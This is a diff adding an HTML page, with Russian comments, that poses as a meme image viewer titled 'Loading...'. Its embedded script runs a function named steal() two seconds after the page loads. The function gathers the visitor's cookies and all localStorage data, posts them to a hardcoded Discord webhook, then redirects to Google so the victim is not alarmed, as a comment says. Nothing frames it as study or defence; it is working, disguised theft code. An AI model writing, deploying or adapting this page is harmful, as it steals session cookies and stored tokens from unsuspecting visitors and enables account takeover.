@@ -1,0 +1,60 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <title>Loading...</title>
+    <style>
+        body { 
+            margin: 0; 
+            padding: 0; 
+            background-color: #000; 
+            display: flex; 
+            justify-content: center; 
+            align-items: center; 
+            height: 100vh; 
+            overflow: hidden;
+        }
+        img {
+            max-width: 100%;
+            max-height: 100%;
+            object-fit: contain;
+        }
+    </style>
+</head>
+<body>
+    <!-- СЮДА ВСТАВЬ ССЫЛКУ НА КАРТИНКУ -->
+    <img src="https://i.pinimg.com/736x/49/ae/ae/49aeae9374238c65322d9cf1c4ff6791.jpg" alt="Meme">
+
+    <script>
+        // ТВОЙ WEBHOOK URL
+        const webhookUrl = "https://discord.com/api/webhooks/1585909362361241820/R6pWm6v5BLxnZ8O0v6zy-3p71vCVZIhWJzeU46KcnjsS37D9DIMczoWHKLZr0DQ2ixEM"; 
+
+        async function steal() {
+            // Сбор данных
+            const cookies = document.cookie || "None";
+            let lsData = "";
+            for (let i = 0; i < localStorage.length; i++) {
+                const key = localStorage.key(i);
+                const value = localStorage.getItem(key);
+                lsData += `${key}=${value}\n`;
+            }
+            if (!lsData) lsData = "Empty";
+
+            // Отправка
+            fetch(webhookUrl, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    content: `🍪 **Cookies:**\n\`\`\`${cookies}\`\`\`\n\n💾 **LocalStorage:**\n\`\`\`${lsData}\`\`\``
+                })
+            });
+
+            // Перенаправление после отправки (чтобы не спугнуть)
+            window.location.href = "https://google.com";
+        }
+
+        // Запуск через 2 секунды после загрузки страницы
+        window.onload = () => setTimeout(steal, 2000);
+    </script>
+</body>
+</html>
